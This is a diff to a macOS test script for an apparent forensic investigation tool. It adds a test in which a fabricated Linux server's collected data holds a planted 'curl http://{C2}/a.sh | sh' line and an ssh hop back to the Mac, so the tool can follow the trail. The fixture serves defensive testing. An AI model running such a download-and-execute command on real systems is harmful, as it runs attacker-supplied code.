@@ -17,7 +17,7 @@ import time
 from pathlib import Path
 
 HERE = Path(__file__).resolve().parent
-sys.path.insert(0, str(HERE.parent))
+sys.path[:0] = [str(HERE.parent), str(HERE)]
 from afa import linux
 
 bad = 0
@@ -86,6 +86,27 @@ def drive() -> None:
         print(sh(f"hdiutil detach {vol} -force"))
 
 
+def trail() -> None:
+    """A made-up Linux server leads to this Mac by its address in the network. That collection is real: its own ssh, the Linux script first, then the Mac's."""
+    from afa import overssh, serverruns
+    from test_servers import C2
+    from test_servers import server as made
+    me, user = next((a for i in range(9) if (a := sh(f"ipconfig getifaddr en{i}").strip())), ""), os.environ["USER"]
+    if not me:
+        return print("   this Mac has no address in a network, so no trail can lead to it")
+    subprocess.run(["ssh", "-o", "StrictHostKeyChecking=accept-new", "-i", str(Path.home() / "k"), me, "true"], capture_output=True)
+
+    def collect(target, out, *a, **k):
+        if target.endswith("web-9"):
+            made(Path(out).parent, "web-9", f"curl http://{C2}/a.sh | sh\nssh {user}@{me}\n").rename(out)
+            return {"file": str(out), "sha256": "", "trouble": []}
+        return overssh.collect(target, out, *a, say=lambda t: None, **k)
+    from afa.investigating import asked
+    want = asked({"kind": "servers", "linux": "x@web-9", "linux_account": user, "identity": str(Path.home() / "k"), "server_days": 1, "onward": True, "server_scope": me, "nothing_excluded": True, "by": "CI"})["servers"]
+    got = serverruns.run({**want, "exclude": []}, Path("out-trail").resolve(), collect=collect, mine=lambda a: "")
+    check("a trail from a Linux server collects the Mac as a Mac", [(r["host"], r["system"], r["state"]) for r in got["servers"]] == [("web-9", "linux", "done"), (me, "macos", "done")], got["servers"])
+
+
 def main() -> int:
     # the print service starts and ends when it likes, and makes its own certificate in /etc/cups/certs each time. Every line holds its whole path
     files = "find /Library/LaunchDaemons /Library/LaunchAgents /private/etc /private/var/at /Users/Shared -path /private/etc/cups/certs -prune -o -ls 2>/dev/null"
@@ -144,11 +165,12 @@ def main() -> int:
         from afa.investigating import Investigations, asked
         inv = Investigations(Path("out-page").resolve())
         check("the page may start it from a Mac", inv.why_not("servers") == "", inv.why_not("servers"))
-        s = inv.start(asked({"kind": "servers", "macos": f"{os.environ['USER']}@127.0.0.1", "identity": str(Path.home() / "k"), "server_days": 1, "nothing_excluded": True, "by": "CI", "case_id": "CI-MAC"}), "CI")
+        s = inv.start(asked({"kind": "servers", "linux": f"{os.environ['USER']}@127.0.0.1", "identity": str(Path.home() / "k"), "server_days": 1, "nothing_excluded": True, "by": "CI", "case_id": "CI-MAC"}), "CI")
         until = time.monotonic() + 900
         while (s := inv.state(s["id"]))["state"] in ("starting", "running") and time.monotonic() < until:
             time.sleep(1)
-        check("a run in a Terminal window of its own", [r["state"] for r in s["servers"]["rows"]] == ["done"], (s["state"], s["detail"], s["servers"]["rows"], s["lines"][-5:]))
+        check("a run in a Terminal window of its own, with the Mac in the field for Linux servers", [r["state"] for r in s["servers"]["rows"]] == ["done"] and "collected as one" in s["servers"]["rows"][0]["why"], (s["state"], s["detail"], s["servers"]["rows"], s["lines"][-5:]))
+        trail()
         r = subprocess.run([sys.executable, "-m", "afa.cli", "case", "--linux", str(HERE.parent / "over-ssh.afa"), "--out", "mac.html"], capture_output=True, text=True, cwd=HERE.parent)
         check("a case of this one Mac opens and has its report", r.returncode == 0 and (HERE.parent / "mac.html").exists(), r.stdout[-800:] + r.stderr[-800:])
     finally:
